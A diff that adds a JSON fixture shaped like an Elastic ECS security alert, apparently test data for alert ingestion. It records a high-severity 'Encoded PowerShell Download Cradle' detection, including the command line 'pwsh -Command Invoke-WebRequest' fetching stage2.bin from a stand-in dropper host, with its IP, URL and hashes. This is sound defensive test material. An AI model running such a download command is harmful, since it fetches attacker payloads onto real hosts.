@@ -1,0 +1,35 @@
+{
+  "source_system": "elastic_ecs",
+  "external_alert_id": "ECS-987654",
+  "payload": {
+    "@timestamp": "2026-12-20T16:05:33Z",
+    "rule": {
+      "name": "Encoded PowerShell Download Cradle Detected",
+      "severity": "high",
+      "description": "Detected PowerShell downloading payload from hxxp://dropper-host[.]net/stage2.bin with hash 44d88612fea8a8f36de82e1278abb02f."
+    },
+    "host": {
+      "name": "fin-app02.corp.local",
+      "ip": ["10.20.4.22"],
+      "os": { "family": "linux" }
+    },
+    "user": {
+      "name": "svc_deploy",
+      "email": "svc_deploy@corp.local",
+      "domain": "CORP"
+    },
+    "process": {
+      "name": "pwsh",
+      "command_line": "pwsh -Command Invoke-WebRequest http://dropper-host.net/stage2.bin",
+      "pid": 9021,
+      "parent": { "name": "bash" },
+      "hash": {
+        "sha256": "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"
+      }
+    },
+    "source": { "ip": "10.20.4.22" },
+    "destination": { "ip": "185.220.101.77", "port": 80, "domain": "dropper-host.net" },
+    "url": { "full": "http://dropper-host.net/stage2.bin" },
+    "user_agent": { "original": "PowerShell/7.4" }
+  }
+}
